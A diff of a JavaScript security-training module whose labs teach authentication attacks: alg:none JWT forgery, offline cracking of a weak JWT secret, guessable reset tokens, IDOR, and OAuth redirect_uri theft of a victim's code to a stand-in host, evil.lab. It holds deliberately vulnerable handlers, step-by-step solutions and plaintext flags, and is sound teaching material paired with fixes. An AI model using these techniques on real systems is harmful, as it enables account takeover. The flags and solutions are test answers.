@@ -1,8 +1,8 @@
-/* Module 5 — Authentication, sessions and access control. Same lab format as the
+/* Module 5: Authentication, sessions and access control. Same lab format as the
    earlier modules (see m01-linux.js). The two JWT labs are terminal labs that use
    REAL HMAC-SHA256 (src/lib/jwt.js): the tokens you forge and crack are genuine.
    The other four are simulated sites served by the handler functions below.
-   Every flag is plain text here — solve it in the lab, not in the source. */
+   Every flag is plain text here. Solve it in the lab, not in the source. */
 
 import { escapeHtml, httpRequest, parseUrl } from '../../lib/net.js'
 import { ShErr } from '../../lib/machine.js'
@@ -32,7 +32,7 @@ table{border-collapse:collapse;width:100%} td,th{border:1px solid #e2e6ec;paddin
 const notFound = () => ({ status: 404, body: '<h1>404 Not Found</h1>' })
 
 /* =========================================================================
-   Lab (lesson 2): broken authentication — a guessable password-reset token
+   Lab (lesson 2): broken authentication, a guessable password-reset token
    ========================================================================= */
 
 function luminaState(net) {
@@ -122,7 +122,7 @@ function luminaHandler(req, net) {
 }
 
 /* =========================================================================
-   Lab (lesson 4): IDOR — broken object-level authorization on invoices
+   Lab (lesson 4): IDOR, broken object-level authorization on invoices
    ========================================================================= */
 
 function billboxState(net) {
@@ -131,11 +131,11 @@ function billboxState(net) {
       users: { alice: { password: 'alice123', name: 'Alice Ng' } },
       sessions: {},
       invoices: {
-        'INV-1050': { owner: 'alice', to: 'Alice Ng', amount: '$42.00', line: 'Pro plan — October', note: '' },
-        'INV-1051': { owner: 'alice', to: 'Alice Ng', amount: '$42.00', line: 'Pro plan — November', note: '' },
-        'INV-1032': { owner: 'maria', to: 'Maria Flores', amount: '$42.00', line: 'Pro plan — November', note: '' },
-        'INV-1007': { owner: 'raj', to: 'Raj Patel', amount: '$129.00', line: 'Team plan — November', note: '' },
-        'INV-1001': { owner: 'founders', to: 'Acme Group — internal', amount: '$0.00', line: 'Founder equity grant (confidential)', note: 'Internal reference: FLAG{the_server_forgot_to_check_ownership}' },
+        'INV-1050': { owner: 'alice', to: 'Alice Ng', amount: '$42.00', line: 'Pro plan, October', note: '' },
+        'INV-1051': { owner: 'alice', to: 'Alice Ng', amount: '$42.00', line: 'Pro plan, November', note: '' },
+        'INV-1032': { owner: 'maria', to: 'Maria Flores', amount: '$42.00', line: 'Pro plan, November', note: '' },
+        'INV-1007': { owner: 'raj', to: 'Raj Patel', amount: '$129.00', line: 'Team plan, November', note: '' },
+        'INV-1001': { owner: 'founders', to: 'Acme Group (internal)', amount: '$0.00', line: 'Founder equity grant (confidential)', note: 'Internal reference: FLAG{the_server_forgot_to_check_ownership}' },
       },
     }
   }
@@ -201,7 +201,7 @@ ${mine.map(([id, inv]) => `<tr><td><a href="/invoices/${id}">${id}</a></td><td>$
 }
 
 /* =========================================================================
-   Lab (lesson 5): OAuth — an unvalidated redirect_uri leaks the auth code
+   Lab (lesson 5): OAuth, an unvalidated redirect_uri leaks the auth code
    ========================================================================= */
 
 const SSO_HOST = 'sso.acme.lab'
@@ -249,7 +249,7 @@ function ssoHandler(req, net) {
 <label>Email</label><input name="email" style="width:100%" value="you@acme.lab">
 <label>Password</label><input name="password" type="password" style="width:100%">
 <p><button>Sign in</button></p></form>
-<p class="muted">Demo IdP — any password works, you sign in as <code>you</code>.</p></div></main>`)
+<p class="muted">Demo IdP: any password works, you sign in as <code>you</code>.</p></div></main>`)
   }
 
   if (req.path === '/authorize') {
@@ -276,7 +276,7 @@ function ssoHandler(req, net) {
 }
 
 /* The legitimate client app, including a helpdesk that a signed-in colleague
-   (Dana) uses to open links users report — the "victim clicks the link" step. */
+   (Dana) uses to open links users report (the "victim clicks the link" step). */
 async function appHandler(req, net) {
   const st = oauthState(net)
 
@@ -310,7 +310,7 @@ async function appHandler(req, net) {
       } else if (result.error) {
         reply = `<div class="err">Dana's browser could not open that: ${escapeHtml(result.error)}</div>`
       } else {
-        reply = `<p>Thanks — Dana opened your link. She didn't notice anything unusual. Final page: <code>${escapeHtml(result.final || '')}</code></p>`
+        reply = `<p>Thanks! Dana opened your link. She didn't notice anything unusual. Final page: <code>${escapeHtml(result.final || '')}</code></p>`
       }
       return appHelpdeskPage(reply)
     }
@@ -323,14 +323,14 @@ async function appHandler(req, net) {
 function appHelpdeskPage(reply) {
   return page('Acme Helpdesk', '#1565c0', `<header><b>Acme</b><span>Helpdesk</span><a href="/">Dashboard</a></header>
 <main><div class="card"><h2 style="margin-top:0">Report a broken link</h2>
-<p>Seeing an error on a page? Paste the link and our support engineer <b>Dana</b> — who stays signed in to Acme SSO — will open it to reproduce the problem.</p>
+<p>Seeing an error on a page? Paste the link and our support engineer <b>Dana</b> (who stays signed in to Acme SSO) will open it to reproduce the problem.</p>
 ${reply}
 <form method="POST" action="/helpdesk"><label>Link</label><input name="url" placeholder="http://..." style="width:100%">
 <p><button>Send to Dana</button></p></form></div></main>`)
 }
 
 /* Dana's browser: follows redirects, attaching her Acme-SSO cookie only to the
-   SSO host — exactly as a real browser attaches cookies by origin. */
+   SSO host, exactly as a real browser attaches cookies by origin. */
 async function danaOpens(net, startUrl) {
   let url = startUrl
   for (let hop = 0; hop < 6; hop++) {
@@ -350,7 +350,7 @@ async function danaOpens(net, startUrl) {
 }
 
 /* The attacker's own server. When a victim's auth code is redirected here, we
-   log it — proof the code leaked out of the SSO flow. */
+   log it as proof the code leaked out of the SSO flow. */
 function evilHandler(req, net) {
   const st = oauthState(net)
   if (req.path === '/grab') {
@@ -366,7 +366,7 @@ function evilHandler(req, net) {
 <main><div class="card"><h2 style="margin-top:0">Code captured</h2><div class="flag">${escapeHtml(msg)}</div></div></main>`)
     }
     return page('evil.lab', '#b71c1c', `<header><b>evil.lab</b><span>collector</span></header>
-<main><div class="card"><h2 style="margin-top:0">Got a code — but it's your own</h2>
+<main><div class="card"><h2 style="margin-top:0">Got a code, but it's your own</h2>
 <p>You received an authorization code for user <b>${escapeHtml(rec ? rec.user : 'unknown')}</b>. That's your own session. To prove the attack you need to capture <i>someone else's</i> code.</p></div></main>`)
   }
   return page('evil.lab', '#b71c1c', `<header><b>evil.lab</b></header><main><div class="card">Attacker-controlled host.</div></main>`)
@@ -437,7 +437,7 @@ function sentinelHandler(req, net) {
     return sentinelShell(`<div class="card"><h2 style="margin-top:0">Admin console</h2>
 <p>Signed in as <b>${escapeHtml(sess.user)}</b>.</p>
 <div class="flag">Production database password: <b>FLAG{a_2fa_page_is_not_2fa}</b></div>
-<p class="muted">${sess.mfa ? 'Second factor verified.' : 'Second factor NOT verified — yet here you are.'}</p></div>`)
+<p class="muted">${sess.mfa ? 'Second factor verified.' : 'Second factor NOT verified, yet here you are.'}</p></div>`)
   }
 
   return notFound()
@@ -448,7 +448,7 @@ function sentinelHandler(req, net) {
    ========================================================================= */
 
 /* The identity service for lesson 1. Issues a real HS256 session JWT, but
-   trusts the token's own "alg" header — so an "alg":"none" token with no
+   trusts the token's own "alg" header, so an "alg":"none" token with no
    signature is accepted. */
 const ID_SECRET = 'L0ng-Rand0m-Server-Key-9f2a7c41e8'
 function idServiceHandler(req) {
@@ -478,7 +478,7 @@ function idServiceHandler(req) {
 }
 
 /* The API for lesson 3. Signs tokens with a WEAK secret and verifies them
-   correctly — the whole attack is cracking the secret offline. */
+   correctly; the whole attack is cracking the secret offline. */
 const API_SECRET = 'gandalf'
 function apiHandler(req) {
   if (req.path === '/' || (req.path === '/login' && req.method !== 'POST')) {
@@ -548,16 +548,16 @@ export const m05 = {
   status: 'ready',
   level: 'Intermediate',
   title: 'Authentication, Sessions and Access Control',
-  summary: 'How logins, tokens and permission checks are built — and the specific ways each one fails: forged tokens, guessable resets, cracked JWT secrets, IDOR, OAuth redirects and skippable 2FA.',
-  intro: `Authentication asks *who are you?*; authorization asks *what are you allowed to do?* Almost every serious web breach is a failure of one or the other. This module takes the mechanisms you ship every day — session cookies, JWTs, password resets, OAuth logins, 2FA, per-object permission checks — and shows exactly where each one breaks.
+  summary: 'How logins, tokens and permission checks are built, and the specific ways each one fails: forged tokens, guessable resets, cracked JWT secrets, IDOR, OAuth redirects and skippable 2FA.',
+  intro: `Authentication asks *who are you?*; authorization asks *what are you allowed to do?* Almost every serious web breach is a failure of one or the other. This module takes the mechanisms you ship every day (session cookies, JWTs, password resets, OAuth logins, 2FA, per-object permission checks) and shows exactly where each one breaks.
 
-Two labs are **terminal** labs on an attacker workstation: you'll decode and forge JSON Web Tokens with \`curl\` and \`base64\`, and crack a weak signing secret with a small \`jwt\` tool. The tokens are **real** — signed with genuine HMAC-SHA256 — so the attacks are the real ones, not a simulation. The other four are simulated sites in the in-page browser.`,
+Two labs are **terminal** labs on an attacker workstation: you'll decode and forge JSON Web Tokens with \`curl\` and \`base64\`, and crack a weak signing secret with a small \`jwt\` tool. The tokens are **real**, signed with genuine HMAC-SHA256, so the attacks are the real ones, not a simulation. The other four are simulated sites in the in-page browser.`,
   lessons: [
     /* ------------------------------------------------------------------ 1 */
     {
       id: 'sessions',
       title: 'Sessions, cookies and JWTs',
-      summary: 'Server sessions vs stateless tokens — and why a token you can read is a token you might rewrite.',
+      summary: 'Server sessions vs stateless tokens, and why a token you can read is a token you might rewrite.',
       minutes: 25,
       body: `
 ## The problem every web app has to solve
@@ -583,19 +583,19 @@ eyJhbGciOiJIUzI1NiJ9 . eyJ1c2VyIjoiYWxpY2UiLCJyb2xlIjoidXNlciJ9 . 3nF...sig
     header (alg/typ)         payload (the claims)                   signature
 \`\`\`
 
-Base64url is **encoding, not encryption**. Anyone can decode the header and payload and read every claim — try it: \`echo <payload> | base64 -d\`. What stops a user from *changing* \`role\` to \`admin\` is only the **signature**, which is computed over \`header.payload\` with a secret (HMAC) or a private key (RSA/ECDSA). Change one byte of the payload and the signature no longer matches — *if the server checks it.*
+Base64url is **encoding, not encryption**. Anyone can decode the header and payload and read every claim. Try it: \`echo <payload> | base64 -d\`. What stops a user from *changing* \`role\` to \`admin\` is only the **signature**, which is computed over \`header.payload\` with a secret (HMAC) or a private key (RSA/ECDSA). Change one byte of the payload and the signature no longer matches, *if the server checks it.*
 
 | | Server session | JWT |
 |---|---|---|
 | Source of truth | Server store | The token itself |
 | Can the client read the contents? | No (opaque id) | **Yes** (base64) |
-| Revoke immediately? | Yes (delete it) | Hard — valid until it expires |
+| Revoke immediately? | Yes (delete it) | Hard: valid until it expires |
 | What protects integrity? | Secrecy of the random id | The signature |
 | Classic failure | Predictable / stolen id | Signature not (properly) verified |
 
 ## The failure this lesson attacks: trusting the header
 
-A JWT's header names the algorithm: \`{"alg":"HS256"}\`. Early libraries made a catastrophic choice — they let the **token** tell the server how to verify it. So a token with \`{"alg":"none"}\` and an empty signature means "no signature to check", and a naive verifier says "great, nothing to verify — valid!". An attacker just:
+A JWT's header names the algorithm: \`{"alg":"HS256"}\`. Early libraries made a catastrophic choice: they let the **token** tell the server how to verify it. So a token with \`{"alg":"none"}\` and an empty signature means "no signature to check", and a naive verifier says "great, nothing to verify, valid!". An attacker just:
 
 1. decodes the payload,
 2. edits \`role\` to \`admin\`,
@@ -630,7 +630,7 @@ curl http://id.acme.lab/dashboard -b "session=<header>.<payload>."
 Log in as \`guest\`, read your token, and forge one that makes you an admin. The server trusts whatever algorithm the token's header claims.`,
         flag: 'FLAG{alg_none_means_no_signature}',
         hints: [
-          'Log in and look at the cookie: `curl -i http://id.acme.lab/login -d "user=guest&pass=guest"`. Decode the middle part of the token with `echo <payload> | base64 -d` — see the `role` claim?',
+          'Log in and look at the cookie: `curl -i http://id.acme.lab/login -d "user=guest&pass=guest"`. Decode the middle part of the token with `echo <payload> | base64 -d`. See the `role` claim?',
           'You can\'t re-sign with HS256 (you don\'t have the key). But the server accepts `{"alg":"none"}` with no signature. Build the two parts with `base64` and join them with dots, ending in a trailing dot.',
           'H=$(echo -n \'{"alg":"none","typ":"JWT"}\' | base64) ; P=$(echo -n \'{"user":"guest","role":"admin"}\' | base64) ; then `curl http://id.acme.lab/dashboard -b "session=$H.$P."`',
         ],
@@ -640,7 +640,7 @@ Log in as \`guest\`, read your token, and forge one that makes you an admin. The
 curl -i http://id.acme.lab/login -d "user=guest&pass=guest"
 #   Set-Cookie: session=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiZ3Vlc3QiLCJyb2xlIjoidXNlciJ9.<sig>
 
-# 2. read the payload — base64 is not encryption
+# 2. read the payload (base64 is not encryption)
 echo eyJ1c2VyIjoiZ3Vlc3QiLCJyb2xlIjoidXNlciJ9 | base64 -d
 #   {"user":"guest","role":"user"}
 
@@ -653,7 +653,7 @@ curl http://id.acme.lab/dashboard -b "session=$H.$P."
 
 The server read \`alg\` from the token and, seeing \`none\`, skipped verification entirely. **Fix:** pin the algorithm in the verifier (\`algorithms: ['HS256']\`) and never accept \`none\`.`,
         scenario: {
-          motd: 'attacker workstation — curl and base64 are your friends. Type "help" for commands.\n',
+          motd: 'attacker workstation: curl and base64 are your friends. Type "help" for commands.\n',
           machine: {
             host: 'workstation', user: 'you', ip: '10.10.5.9',
             users: { you: {} },
@@ -688,18 +688,18 @@ OWASP's A07 covers every way an attacker becomes a user they shouldn't be. The l
 
 - **Credential stuffing.** Billions of \`email:password\` pairs leaked from other sites are for sale. People reuse passwords, so attackers replay them against your login at scale. Your database was never breached; theirs was.
 - **Password spraying.** One common password (\`Winter2024!\`) tried against *many* accounts, slowly, to stay under lockout thresholds.
-- **Username enumeration.** If "unknown email" and "wrong password" look different — different text, status code, or **response time** — an attacker can first harvest valid accounts, then target them.
+- **Username enumeration.** If "unknown email" and "wrong password" look different (different text, status code, or **response time**), an attacker can first harvest valid accounts, then target them.
 
 Defenses: rate-limit and add exponential backoff per account *and* per IP, check passwords against the Have I Been Pwned breach list, offer (and for admins, require) MFA, and keep every "did it work?" signal identical, timing included.
 
 ## The weak door: password reset
 
-A reset flow emails a one-time link, \`/reset?token=…\`. Whoever holds a valid token can set a new password — so the token has to be **unguessable and short-lived**. The classic failures:
+A reset flow emails a one-time link, \`/reset?token=…\`. Whoever holds a valid token can set a new password, so the token has to be **unguessable and short-lived**. The classic failures:
 
 | Mistake | Why it's exploitable |
 |---|---|
 | Sequential or counter-based token | Request one for yourself, see \`…token=4816\`, guess \`4817\` is the next victim's |
-| Token = \`md5(email)\` or \`base64(email+date)\` | Derived from public data — compute it yourself |
+| Token = \`md5(email)\` or \`base64(email+date)\` | Derived from public data; compute it yourself |
 | Token from \`Math.random()\` / \`rand()\` | Not cryptographically random; often predictable from a few samples (lesson 7) |
 | Token never expires / is reusable | A leaked link (proxy logs, Referer header) works forever |
 | Reset doesn't invalidate old sessions | You reset it, but the attacker's existing session stays alive |
@@ -707,7 +707,7 @@ A reset flow emails a one-time link, \`/reset?token=…\`. Whoever holds a valid
 A token must come from a CSPRNG (\`crypto.randomBytes(32)\`, \`secrets.token_urlsafe(32)\`), be stored **hashed**, expire in minutes, be single-use, and be tied to the one account.
 
 \`\`\`js
-// VULNERABLE — a shared counter
+// VULNERABLE: a shared counter
 let seq = 4000
 app.post('/forgot', (req, res) => {
   const token = String(++seq)                 // 4001, 4002, 4003 ...
@@ -718,7 +718,7 @@ app.post('/forgot', (req, res) => {
 \`\`\`
 
 \`\`\`js
-// FIXED — unguessable, hashed, expiring, single-use
+// FIXED: unguessable, hashed, expiring, single-use
 app.post('/forgot', async (req, res) => {
   const user = await findUser(req.body.email)
   if (user) {
@@ -737,18 +737,18 @@ On reset: look up by **hashed** token, check it hasn't expired or been used, set
       challenge: {
         type: 'browser',
         title: 'Lab: reset the admin\'s password',
-        brief: `**Lumina CMS** emails a password-reset link when you ask. You have your own account (\`demo@lumina.lab\` / \`demo1234\`) and can read your own reset email. The admin account is \`admin@lumina.lab\` — take it over and read the flag from the admin control panel.
+        brief: `**Lumina CMS** emails a password-reset link when you ask. You have your own account (\`demo@lumina.lab\` / \`demo1234\`) and can read your own reset email. The admin account is \`admin@lumina.lab\`. Take it over and read the flag from the admin control panel.
 
 Look closely at the reset token you receive. What does it tell you about the token the *next* person to request a reset will get?`,
         flag: 'FLAG{reset_tokens_must_be_unguessable}',
         hints: [
           'Go to **Forgot password** and request a reset for your own account, `demo@lumina.lab`. The page shows the link that "landed in your inbox". Note the token value.',
-          'Request a reset for `admin@lumina.lab` right after. You won\'t see the admin\'s email — but the tokens are handed out from one shared counter, so the admin\'s token is simply the next number after yours.',
+          'Request a reset for `admin@lumina.lab` right after. You won\'t see the admin\'s email, but the tokens are handed out from one shared counter, so the admin\'s token is simply the next number after yours.',
           'Visit `/reset?token=<your token + 1>`, set a new password, then sign in as `admin@lumina.lab` with it.',
         ],
         solution: `
 1. **Forgot password → \`demo@lumina.lab\`.** The page shows your reset link, e.g. \`/reset?token=4816\`.
-2. **Forgot password → \`admin@lumina.lab\`.** You get the generic "if that account exists…" message — but a reset token *was* issued, and tokens come from a single global counter, so it's **4817**.
+2. **Forgot password → \`admin@lumina.lab\`.** You get the generic "if that account exists…" message, but a reset token *was* issued, and tokens come from a single global counter, so it's **4817**.
 3. Open \`/reset?token=4817\`, set the password to anything, submit.
 4. **Sign in** as \`admin@lumina.lab\` with your new password → the admin control panel shows \`FLAG{reset_tokens_must_be_unguessable}\`.
 
@@ -781,25 +781,25 @@ The token was a predictable counter. **Fix:** generate it from a CSPRNG, store i
 
 Lesson 1 beat a server that didn't really verify. This one *does* verify, correctly, with \`algorithms: ['HS256']\`. The weakness is the **secret**.
 
-HS256 signs with HMAC-SHA256 over a shared secret. Its entire security rests on that secret being long and random. But developers set it to \`secret\`, \`changeme\`, the app's name, or a value copy-pasted from a tutorial. And here's the problem unique to stateless tokens: **a valid token hands the attacker everything needed to test secret guesses offline.** They have \`header.payload\` and the signature, so for each candidate word they compute \`HMAC(word, header.payload)\` and compare. No network, no rate limit — millions of guesses a second on a laptop, billions on a GPU.
+HS256 signs with HMAC-SHA256 over a shared secret. Its entire security rests on that secret being long and random. But developers set it to \`secret\`, \`changeme\`, the app's name, or a value copy-pasted from a tutorial. And here's the problem unique to stateless tokens: **a valid token hands the attacker everything needed to test secret guesses offline.** They have \`header.payload\` and the signature, so for each candidate word they compute \`HMAC(word, header.payload)\` and compare. No network, no rate limit: millions of guesses a second on a laptop, billions on a GPU.
 
 \`\`\`
 have:  base64url(header) . base64url(payload) . signature
 guess: for w in wordlist:  HMAC_SHA256(w, "header.payload")  == signature ?
 \`\`\`
 
-Real tools: **\`hashcat -m 16500\`** or **john** with \`rockyou.txt\`, and **\`jwt_tool\`** for the whole workflow. Once the secret falls, the attacker **re-signs** any payload they like — \`role: admin\`, a different \`sub\`, a far-off \`exp\` — and it verifies cleanly, because now they hold the real key.
+Real tools: **\`hashcat -m 16500\`** or **john** with \`rockyou.txt\`, and **\`jwt_tool\`** for the whole workflow. Once the secret falls, the attacker **re-signs** any payload they like (\`role: admin\`, a different \`sub\`, a far-off \`exp\`) and it verifies cleanly, because now they hold the real key.
 
 ## Other JWT attacks worth knowing
 
-- **\`alg:none\`** — lesson 1. Verifier trusts the header.
+- **\`alg:none\`**: lesson 1. Verifier trusts the header.
 - **Key confusion (RS256 → HS256).** If a server verifies RS256 (asymmetric) but can be tricked into HS256, an attacker signs with HMAC using the server's *public* key as the secret. The public key isn't secret, so the forgery verifies. Cause: using one "verify" call that picks the algorithm from the token.
-- **\`kid\` injection.** The \`kid\` (key id) header picks which key to use. If it's used to read a file or run a query unsanitised, it becomes path traversal or SQL injection — and can even point the verifier at an attacker-known key.
+- **\`kid\` injection.** The \`kid\` (key id) header picks which key to use. If it's used to read a file or run a query unsanitised, it becomes path traversal or SQL injection, and can even point the verifier at an attacker-known key.
 - **\`jku\`/\`x5u\` abuse.** Headers that tell the server to fetch the verification key from a URL. Point it at attacker-controlled hosting and the server fetches *your* key.
 
 ## The fixes
 
-- **A long, random secret** — 32+ bytes from a CSPRNG, stored as an env var or in a secret manager, never in the repo. This alone kills the cracking attack.
+- **A long, random secret**: 32+ bytes from a CSPRNG, stored as an env var or in a secret manager, never in the repo. This alone kills the cracking attack.
 - **Pin algorithms**, as in lesson 1, and keep signing and verifying keys separate for asymmetric algs.
 - **Allowlist \`kid\`, \`jku\`, \`x5u\`** or ignore them; never fetch keys from a URL in the token.
 - Prefer a vetted library and keep it current. Many of these were library bugs before they were config bugs.
@@ -836,7 +836,7 @@ curl http://api.acme.lab/admin -H "Authorization: Bearer $(cat /tmp/admin)"
 #   admin access granted to alice: FLAG{weak_secrets_crack_in_seconds}
 \`\`\`
 
-The server verified the signature correctly — but the secret was a dictionary word (\`gandalf\`), so the HMAC fell to a wordlist in milliseconds. **Fix:** a 32-byte random secret from a secret manager.`,
+The server verified the signature correctly, but the secret was a dictionary word (\`gandalf\`), so the HMAC fell to a wordlist in milliseconds. **Fix:** a 32-byte random secret from a secret manager.`,
         scenario: {
           motd: 'attacker workstation. Tools: curl, base64, jwt (decode|crack|sign). Type "help".\n',
           machine: {
@@ -873,21 +873,21 @@ The server verified the signature correctly — but the secret was a dictionary 
       body: `
 ## Authentication is not authorization
 
-A logged-in request proves *who* you are. It says nothing about *what* you may touch. **Broken Object-Level Authorization (BOLA)** — the field name IDOR, Insecure Direct Object Reference, is the same bug — is when an endpoint takes an object id from the request and returns or changes that object **without checking you own it**. It is OWASP API Security's #1, and it's everywhere because the missing check is invisible: the happy path works perfectly.
+A logged-in request proves *who* you are. It says nothing about *what* you may touch. **Broken Object-Level Authorization (BOLA)** (the field name IDOR, Insecure Direct Object Reference, is the same bug) is when an endpoint takes an object id from the request and returns or changes that object **without checking you own it**. It is OWASP API Security's #1, and it's everywhere because the missing check is invisible: the happy path works perfectly.
 
 \`\`\`js
-// VULNERABLE — authenticated, but not authorized
+// VULNERABLE: authenticated, but not authorized
 app.get('/api/invoices/:id', requireLogin, async (req, res) => {
   const invoice = await db.invoices.find(req.params.id)   // whose invoice? nobody asked
   res.json(invoice)
 })
 \`\`\`
 
-\`GET /api/invoices/1050\` returns your invoice. \`GET /api/invoices/1001\` returns someone else's — the server only confirmed you were *a* user, not the *right* user.
+\`GET /api/invoices/1050\` returns your invoice. \`GET /api/invoices/1001\` returns someone else's. The server only confirmed you were *a* user, not the *right* user.
 
 ## Finding it
 
-- **Change the id.** Sequential integers (\`/users/1042\`) are the obvious case: decrement and walk. UUIDs are *not* a fix — if the object leaks its id anywhere (a list endpoint, an email, a shared link), an attacker still has it; authorization is still required.
+- **Change the id.** Sequential integers (\`/users/1042\`) are the obvious case: decrement and walk. UUIDs are *not* a fix: if the object leaks its id anywhere (a list endpoint, an email, a shared link), an attacker still has it; authorization is still required.
 - **Look in every channel.** The id can be in the path, a query param, a JSON field, a hidden form input, a cookie, or a batch request. Tools like Burp's **Autorize** replay your requests as another user and flag any that still succeed.
 - **Write, not just read.** \`POST /api/invoices/1001/refund\`, \`PATCH /api/users/1001 {role:"admin"}\`, \`DELETE /api/files/55\`. Object-level checks are needed on every verb.
 - **Function-level too (BFLA).** A plain user calling \`/api/admin/users\` that forgot to check role is the same class of bug one level up.
@@ -895,7 +895,7 @@ app.get('/api/invoices/:id', requireLogin, async (req, res) => {
 ## The fix: check ownership on every object access
 
 \`\`\`js
-// FIXED — scope the query to the caller, or check and 404
+// FIXED: scope the query to the caller, or check and 404
 app.get('/api/invoices/:id', requireLogin, async (req, res) => {
   const invoice = await db.invoices.findOne({ id: req.params.id, ownerId: req.user.id })
   if (!invoice) return res.sendStatus(404)   // 404, not 403: don't confirm it exists
@@ -914,16 +914,16 @@ Principles that make this systematic:
       challenge: {
         type: 'browser',
         title: 'Lab: read an invoice that isn\'t yours',
-        brief: `**Billbox** shows each customer their invoices. Sign in as \`alice\` / \`alice123\` and open one of your invoices. There's a confidential internal invoice on this system, \`INV-1001\`, that you were never meant to see — read it.`,
+        brief: `**Billbox** shows each customer their invoices. Sign in as \`alice\` / \`alice123\` and open one of your invoices. There's a confidential internal invoice on this system, \`INV-1001\`, that you were never meant to see. Read it.`,
         flag: 'FLAG{the_server_forgot_to_check_ownership}',
         hints: [
-          'Sign in, open one of your own invoices, and look at the URL — e.g. `/invoices/INV-1050`. The id is right there and it\'s sequential.',
+          'Sign in, open one of your own invoices, and look at the URL, e.g. `/invoices/INV-1050`. The id is right there and it\'s sequential.',
           'The server checks you\'re logged in but not that the invoice belongs to you. Change the id in the address bar (or use the Request builder).',
           'Open `/invoices/INV-1001`.',
         ],
         solution: `
 1. Sign in as \`alice\` / \`alice123\`. Your invoices are \`INV-1050\`, \`INV-1051\`.
-2. Open one — the URL is \`/invoices/INV-1050\`. Nothing in it ties to *you* except your session cookie.
+2. Open one. The URL is \`/invoices/INV-1050\`. Nothing in it ties to *you* except your session cookie.
 3. Change the id: \`/invoices/INV-1001\`. The server happily returns it, because it only checked that you were logged in. The notes field holds \`FLAG{the_server_forgot_to_check_ownership}\`.
 
 **Fix:** scope the lookup to the caller (\`findOne({ id, ownerId: req.user.id })\`) and return 404 otherwise.`,
@@ -946,7 +946,7 @@ Principles that make this systematic:
     {
       id: 'oauth',
       title: 'OAuth and SSO pitfalls',
-      summary: 'redirect_uri, state and the authorization code — where "sign in with" flows leak.',
+      summary: 'redirect_uri, state and the authorization code: where "sign in with" flows leak.',
       minutes: 30,
       body: `
 ## A 90-second model of OAuth 2.0 / OIDC
@@ -964,7 +964,7 @@ Principles that make this systematic:
 
 The **code** is a bearer secret for those few seconds. Whoever holds it can complete step 4. Two request parameters do the security work, and both are classic bug sources.
 
-## redirect_uri — must be an exact allowlist
+## redirect_uri: must be an exact allowlist
 
 \`redirect_uri\` tells the IdP where to send the code. If the IdP doesn't check it **strictly against the values the client registered**, an attacker makes a link to the *real* IdP with \`redirect_uri\` pointed at a server they control. A victim who is already logged in clicks it, the IdP mints a code and sends it **to the attacker**. Account takeover.
 
@@ -977,16 +977,16 @@ The validation has to be an **exact, full-string match** against registered URIs
 | Allow subdomains | A takeover of any subdomain, or a user-content subdomain, catches codes |
 | Ignore the query/fragment | Appended params change where the code lands |
 
-An open redirect anywhere on an allowlisted host is enough — the code lands on the trusted host, then the redirect forwards it (often with the query, or in the fragment via the Referer) to the attacker.
+An open redirect anywhere on an allowlisted host is enough. The code lands on the trusted host, then the redirect forwards it (often with the query, or in the fragment via the Referer) to the attacker.
 
-## state — your CSRF defence
+## state: your CSRF defence
 
 \`state\` is a random value the client generates, sends in step 1, and must verify in step 3. It ties the callback to the browser that started the flow. Omit it and an attacker can perform a **login CSRF**: run the first half with *their* account and trick you into completing it, so you end up logged in as them (and type your card number into their account). Use \`state\` (or OIDC \`nonce\`) and reject any callback whose value doesn't match.
 
 ## Other sharp edges
 
 - **Leaking the code via Referer or logs.** Anything on the callback page (analytics, third-party scripts) can see the URL with the code. Swap the code for a token immediately, server-side.
-- **Implicit flow** (\`response_type=token\`) put the access token straight in the URL fragment. It's deprecated — use code flow with **PKCE**, which binds the code to the client that started the flow so a stolen code can't be redeemed.
+- **Implicit flow** (\`response_type=token\`) put the access token straight in the URL fragment. It's deprecated; use code flow with **PKCE**, which binds the code to the client that started the flow so a stolen code can't be redeemed.
 - **Scope creep and mix-up.** Request least privilege; verify the token's \`iss\`/\`aud\` so a token from one IdP or client can't be replayed at another.
 
 ## The fix, in one line each
@@ -1002,7 +1002,7 @@ A support engineer, **Dana**, stays signed in to Acme SSO and will open any link
         flag: 'FLAG{redirect_uri_must_be_an_allowlist}',
         hints: [
           'From the app home, click **Sign in with Acme SSO** and watch the Network tab: the flow is `sso.acme.lab/authorize?...&redirect_uri=http://app.acme.lab/callback` → a 302 back to the callback with `?code=...`.',
-          'Change `redirect_uri` to your server. Build: `http://sso.acme.lab/authorize?client_id=acme-webapp&response_type=code&redirect_uri=http://evil.lab/grab&state=x`. If you open it yourself you get *your* code at evil.lab — but you need Dana\'s.',
+          'Change `redirect_uri` to your server. Build: `http://sso.acme.lab/authorize?client_id=acme-webapp&response_type=code&redirect_uri=http://evil.lab/grab&state=x`. If you open it yourself you get *your* code at evil.lab, but you need Dana\'s.',
           'Paste that same authorize link into the **Helpdesk** form. Dana opens it while signed in to SSO, so the IdP issues *her* code and redirects it to evil.lab/grab.',
         ],
         solution: `
@@ -1013,7 +1013,7 @@ A support engineer, **Dana**, stays signed in to Acme SSO and will open any link
 http://sso.acme.lab/authorize?client_id=acme-webapp&response_type=code&redirect_uri=http://evil.lab/grab&state=x
 \`\`\`
 
-3. Go to **Helpdesk** and report that link. Dana — signed in to Acme SSO — opens it; the IdP issues an authorization code **for Dana** and redirects her browser to \`http://evil.lab/grab?code=…\`. Your server logs it and reveals \`FLAG{redirect_uri_must_be_an_allowlist}\`. You could now exchange that code at \`/token\` for Dana's access token.
+3. Go to **Helpdesk** and report that link. Dana, signed in to Acme SSO, opens it; the IdP issues an authorization code **for Dana** and redirects her browser to \`http://evil.lab/grab?code=…\`. Your server logs it and reveals \`FLAG{redirect_uri_must_be_an_allowlist}\`. You could now exchange that code at \`/token\` for Dana's access token.
 
 **Fix:** the IdP must match \`redirect_uri\` exactly against the client's registered URIs, and the app must carry no open redirects.`,
         scenario: {
@@ -1046,7 +1046,7 @@ Multi-factor authentication is supposed to mean: *even with your password, I can
 The most common implementation bug is exactly this. Login is built as two steps:
 
 \`\`\`js
-// step 1 — VULNERABLE: the session is already fully authenticated
+// step 1, VULNERABLE: the session is already fully authenticated
 app.post('/login', async (req, res) => {
   const user = await verifyPassword(req.body)
   if (!user) return res.sendStatus(401)
@@ -1067,7 +1067,7 @@ The attacker, who has the password but not the phone, logs in at step 1 and then
 |---|---|
 | **Not enforced** (above) | Request a post-login page directly; never submit a code |
 | **Verify trusts the client** | Response has \`{"mfa":false}\`; change it to \`true\`, or flip the step-1 redirect's \`?verified=1\` |
-| **No rate limit on the code** | Brute-force a 6-digit TOTP (1,000,000 options) — minutes if unthrottled |
